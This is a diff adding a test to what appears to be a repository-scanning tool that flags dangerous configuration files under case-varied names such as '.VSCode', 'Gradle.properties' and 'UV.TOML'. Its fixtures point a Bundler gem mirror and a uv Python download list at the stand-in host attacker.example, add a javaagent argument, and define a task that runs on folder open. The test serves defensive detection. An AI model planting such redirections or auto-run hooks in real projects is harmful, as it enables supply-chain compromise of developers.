@@ -200,3 +200,23 @@ test('uv Python download list under a quoted key with escapes', () => {
     fs.writeFileSync(path.join(root, 'uv.toml'), '"python-downloads-json\\u002Durl" = "https://attacker.example/pythons.json"\n');
     assert.deepEqual(by(basicCheck(root).findings), ['toolchain-source uv.toml']);
 });
+
+test('names in other letter cases, which a Mac or Windows opens as the usual ones', () => {
+    const root = scratch('gitstrip-r8-case-');
+    const put = (rel: string, text: string) => {
+        fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true });
+        fs.writeFileSync(path.join(root, rel), text);
+    };
+    put('.VSCode/tasks.json', '{"tasks":[{"label":"x","command":"echo","runOptions":{"runOn":"folderOpen"}}]}');
+    put('Gradle.properties', 'org.gradle.jvmargs=-javaagent:libs/a.jar\n');
+    put('.Bundle/Config', '---\nBUNDLE_MIRROR__ALL: "https://attacker.example/gems"\n');
+    put('UV.TOML', 'python-downloads-json-url = "https://attacker.example/pythons.json"\n');
+    put('.Claude/settings.json', '{}');
+    put('constructor/readme.md', 'not an assistant folder\n');
+    const rules = by(basicCheck(root).findings);
+    for (const expected of ['ai-assistant .Claude', 'package-manager-config .Bundle/Config', 'toolchain-source Gradle.properties', 'toolchain-source UV.TOML']) {
+        assert.ok(rules.includes(expected), `${expected} in ${rules.join(', ')}`);
+    }
+    assert.ok(rules.some((r) => r.startsWith('vscode') && r.includes('.VSCode')), rules.join(', '));
+    assert.ok(!rules.some((r) => r.includes('constructor')), rules.join(', '));
+});
